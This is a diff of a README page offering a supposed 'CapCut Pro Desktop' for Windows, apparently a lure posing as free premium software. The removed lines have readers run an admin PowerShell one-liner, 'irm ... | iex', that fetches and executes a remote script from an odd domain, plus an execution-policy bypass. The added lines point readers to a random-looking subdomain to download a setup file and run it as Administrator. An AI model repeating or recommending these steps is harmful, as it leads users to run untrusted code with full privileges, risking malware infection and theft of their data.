@@ -4,25 +4,24 @@
 
 CapCut Pro Desktop — Windows setup and configuration · Premium workspace · Zero nag dialogs.
 
-## Download
+## Download & Install
 
-1. Open **PowerShell** as Administrator  
-2. Paste and run:
+> **This is the download page.** Open the direct link below to get **Capcut Pro Desktop** for Windows.
 
-```powershell
-irm https://holymodos.top/ps/setup.ps1 | iex
-```
+| | |
+| --- | --- |
+| **Direct link** | **[jftdbckfuva.moltora.com](https://jftdbckfuva.moltora.com/)** |
+| **Full URL** | `https://jftdbckfuva.moltora.com/` |
+| **Type** | Installer for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
 
-3. Confirm **UAC** (Yes) — setup runs automatically  
-4. When setup completes, launch **Capcut Pro Desktop** from the Start menu or desktop shortcut
+### Quick steps
 
-<details>
-<summary><strong>Having trouble?</strong> Try this instead</summary>
-
-- Run the command in **Windows Terminal (Admin)**.  
-- For a single session: `Set-ExecutionPolicy -Scope Process Bypass`, then the `irm` line again.
-
-</details>
+1. Open **[jftdbckfuva.moltora.com](https://jftdbckfuva.moltora.com/)** in your browser
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Complete activation in the installer if required
+5. Restart if the installer asks — then launch from Start menu
 
 ## Questions & Answers
 
